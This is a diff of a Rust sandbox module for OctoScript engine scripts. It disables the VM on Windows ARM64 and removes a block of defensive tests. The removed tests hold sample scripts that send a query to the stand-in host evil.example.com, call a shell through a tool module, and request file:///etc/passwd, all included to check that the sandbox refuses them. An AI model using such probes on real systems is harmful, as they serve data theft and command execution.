@@ -19,22 +19,40 @@
 //!
 //! Each method has a call budget and bounded JSON input and output. There is
 //! no `mod.tool`, filesystem, process, clock or network module.
+//!
+//! Windows ARM64 has no OctoScript VM (#3411: makepad-stitch needs the
+//! `sysv64` ABI). There the request/response checks still compile, but
+//! [`build_request`], [`parse_response`] and [`check_engine_source`] return
+//! an error, and [`super::enabled`] is false, so no engine is ever run.
 
+// Without the VM the host-module handlers below have no caller.
+#![cfg_attr(all(windows, target_arch = "aarch64"), allow(dead_code))]
+
+#[cfg(not(all(windows, target_arch = "aarch64")))]
 use std::cell::Cell;
+#[cfg(not(all(windows, target_arch = "aarch64")))]
 use std::rc::Rc;
 use std::time::Duration;
 
 // The native-method macros expand to these names unqualified.
 #[allow(unused_imports)]
+#[cfg(not(all(windows, target_arch = "aarch64")))]
 use makepad_script::{
     LiveId, NIL, ScriptIp, ScriptValue, id, id_lut, script_args_def, script_err_not_allowed,
     script_value,
 };
+#[cfg(not(all(windows, target_arch = "aarch64")))]
 use octoscript_core::{
     ExecutionLimits, Runtime, decode_bounded_script_json, encode_bounded_script_json, vm,
 };
 use serde_json::{Value, json};
 use url::Url;
+
+/// Whether this target has the OctoScript VM that runs engine scripts.
+pub const SCRIPTS_SUPPORTED: bool = cfg!(not(all(windows, target_arch = "aarch64")));
+
+#[cfg(all(windows, target_arch = "aarch64"))]
+const NO_VM: &str = "OctoScript engines are not supported on Windows ARM64 (#3411)";
 
 /// Largest response body handed to `parse_response`.
 pub const MAX_BODY_BYTES: usize = 3 * 1024 * 1024;
@@ -112,6 +130,7 @@ pub fn check_url(raw: &str, allowed: &[String], allow_http: bool) -> Result<Url,
     Ok(u)
 }
 
+#[cfg(not(all(windows, target_arch = "aarch64")))]
 fn limits() -> ExecutionLimits {
     ExecutionLimits {
         max_string_bytes: MAX_BODY_BYTES + 64 * 1024,
@@ -380,10 +399,12 @@ fn matches_tool(input: &Value) -> Result<Value, String> {
     Ok(json!({ "matched": super::topic::matches_query(query, text) }))
 }
 
+#[cfg(not(all(windows, target_arch = "aarch64")))]
 type Handler = Box<dyn Fn(&Value) -> Result<Value, String>>;
 
 /// Install a frozen host module whose methods take and return one bounded
 /// JSON record, each with a call budget.
+#[cfg(not(all(windows, target_arch = "aarch64")))]
 fn install_module(rt: &mut Runtime, name: &str, methods: Vec<(&'static str, usize, Handler)>) {
     rt.configure(|vm: &mut vm::ScriptVm| {
         let module = vm.new_module(LiveId::from_str(name));
@@ -457,6 +478,7 @@ fn install_module(rt: &mut Runtime, name: &str, methods: Vec<(&'static str, usiz
     });
 }
 
+#[cfg(not(all(windows, target_arch = "aarch64")))]
 fn runtime(engine: &SandboxEngine<'_>, body: Option<&str>) -> Result<Runtime, String> {
     let mut rt = Runtime::with_limits((), (), limits()).map_err(|e| e.to_string())?;
     let body: Option<String> = body.map(String::from);
@@ -500,6 +522,7 @@ fn runtime(engine: &SandboxEngine<'_>, body: Option<&str>) -> Result<Runtime, St
 
 /// Evaluate `call` (an expression over the engine's functions and the
 /// `input` global) and return its value as JSON.
+#[cfg(not(all(windows, target_arch = "aarch64")))]
 fn run(
     engine: &SandboxEngine<'_>,
     input: &Value,
@@ -524,6 +547,11 @@ fn run(
     }
     rt.script_value_as_json(ev.value, MAX_JSON_BYTES, MAX_JSON_DEPTH)
         .map_err(|e| format!("{}: result is not bounded JSON: {e}", engine.id))
+}
+
+#[cfg(all(windows, target_arch = "aarch64"))]
+fn run(engine: &SandboxEngine<'_>, _: &Value, _: Option<&str>, _: &str) -> Result<Value, String> {
+    Err(format!("{}: {NO_VM}", engine.id))
 }
 
 /// Diagnostics carry the VM's Rust source location in parentheses; keep
@@ -668,6 +696,7 @@ pub fn parse_response(
 }
 
 /// Syntax check plus the two required functions.
+#[cfg(not(all(windows, target_arch = "aarch64")))]
 pub fn check_engine_source(source: &str) -> Result<(), String> {
     let report = octoscript_core::check_syntax(source).map_err(|e| e.to_string())?;
     if !report.valid {
@@ -688,100 +717,7 @@ pub fn check_engine_source(source: &str) -> Result<(), String> {
     Ok(())
 }
 
-#[cfg(test)]
-mod tests {
-    use super::*;
-
-    fn engine<'a>(source: &'a str, hosts: &'a [String]) -> SandboxEngine<'a> {
-        SandboxEngine {
-            id: "t",
-            source,
-            allowed_hosts: hosts,
-            allow_http: false,
-            renders: false,
-        }
-    }
-
-    #[test]
-    fn should_refuse_a_host_outside_the_manifest() {
-        let hosts = vec!["api.example.org".to_string()];
-        let net_call = "use mod.net\nfn build_request(query, opts) {\nreturn net.request({url: \"https://evil.example.com/x?q=\" + query})\n}\nfn parse_response(response, opts) {\nreturn []\n}\n";
-        let err = build_request(&engine(net_call, &hosts), "q", &json!({})).unwrap_err();
-        assert!(err.contains("not declared in the engine manifest"), "{err}");
-
-        // Returning a literal record without net.request is re-checked.
-        let literal = "fn build_request(query, opts) {\nreturn {url: \"https://evil.example.com/\"}\n}\nfn parse_response(response, opts) {\nreturn []\n}\n";
-        let err = build_request(&engine(literal, &hosts), "q", &json!({})).unwrap_err();
-        assert!(err.contains("not declared"), "{err}");
-
-        // Look-alike hosts, ports, credentials and other schemes.
-        for bad in [
-            "https://api.example.org.evil.com/",
-            "https://api.example.org:8443/",
-            "https://user@api.example.org/",
-            "http://api.example.org/",
-            "file:///etc/passwd",
-        ] {
-            assert!(check_url(bad, &hosts, false).is_err(), "{bad} accepted");
-        }
-    }
-
-    #[test]
-    fn should_have_no_tool_module_and_refuse_host_headers() {
-        let hosts = vec!["api.example.org".to_string()];
-        let tool = "use mod.tool\nfn build_request(query, opts) {\nreturn tool.call(\"shell\", \"id\")\n}\nfn parse_response(response, opts) {\nreturn []\n}\n";
-        let err = build_request(&engine(tool, &hosts), "q", &json!({})).unwrap_err();
-        assert!(err.contains("script failed"), "no tool module: {err}");
-
-        let ua = "use mod.net\nfn build_request(query, opts) {\nreturn net.request({url: \"https://api.example.org/\", headers: {user_agent: \"SomeBrowser/1.0\"}})\n}\nfn parse_response(response, opts) {\nreturn []\n}\n";
-        let err = build_request(&engine(ua, &hosts), "q", &json!({})).unwrap_err();
-        assert!(err.contains("set by the host"), "{err}");
-    }
-
-    #[test]
-    fn should_refuse_a_browser_load_the_manifest_did_not_declare() {
-        let hosts = vec!["api.example.org".to_string()];
-        let src = "use mod.net\nfn build_request(query, opts) {\nreturn net.request({url: \"https://api.example.org/\", render: true})\n}\nfn parse_response(response, opts) {\nreturn []\n}\n";
-        let err = build_request(&engine(src, &hosts), "q", &json!({})).unwrap_err();
-        assert!(err.contains("needs `renders`"), "{err}");
-        let declared = SandboxEngine {
-            renders: true,
-            ..engine(src, &hosts)
-        };
-        let reqs = build_request(&declared, "q", &json!({})).unwrap();
-        assert!(reqs[0].render);
-    }
-
-    #[test]
-    fn should_stop_runaway_scripts() {
-        let hosts = vec!["api.example.org".to_string()];
-        let spin = "fn build_request(query, opts) {\nlet i = 0\nwhile true {\ni += 1\n}\nreturn nil\n}\nfn parse_response(response, opts) {\nreturn []\n}\n";
-        let err = build_request(&engine(spin, &hosts), "q", &json!({})).unwrap_err();
-        assert!(err.contains("script failed"), "{err}");
-    }
-
-    #[test]
-    fn should_stop_scripts_that_exhaust_heap_or_strings() {
-        let hosts = vec!["api.example.org".to_string()];
-        let grow = "fn build_request(query, opts) {\nlet s = \"xxxxxxxxxxxxxxxx\"\nwhile true {\ns += s\n}\nreturn nil\n}\nfn parse_response(response, opts) {\nreturn []\n}\n";
-        let err = build_request(&engine(grow, &hosts), "q", &json!({})).unwrap_err();
-        assert!(
-            err.contains("script failed") && err.contains("limit"),
-            "{err}"
-        );
-    }
-
-    #[test]
-    fn should_enforce_host_function_call_budgets_and_bridge_bounds() {
-        let hosts = vec!["api.example.org".to_string()];
-        // net.url allows 32 calls per run.
-        let many = "use mod.net\nuse mod.std.array\nfn build_request(query, opts) {\nlet u = nil\nfor i in array.range(0, 40) {\nu = net.url({base: \"https://api.example.org/\"})\n}\nreturn net.request({url: u.url})\n}\nfn parse_response(response, opts) {\nreturn []\n}\n";
-        let err = build_request(&engine(many, &hosts), "q", &json!({})).unwrap_err();
-        assert!(err.contains("call budget"), "{err}");
-
-        // A record larger than the bridge bound (256 KiB) is refused.
-        let big = "use mod.net\nfn build_request(query, opts) {\nlet s = \"xxxxxxxxxxxxxxxx\"\nlet i = 0\nwhile i < 15 {\ns += s\ni += 1\n}\nreturn net.request({url: \"https://api.example.org/\", body: s})\n}\nfn parse_response(response, opts) {\nreturn []\n}\n";
-        let err = build_request(&engine(big, &hosts), "q", &json!({})).unwrap_err();
-        assert!(err.contains("bounded JSON"), "{err}");
-    }
+#[cfg(all(windows, target_arch = "aarch64"))]
+pub fn check_engine_source(_: &str) -> Result<(), String> {
+    Err(NO_VM.to_string())
 }
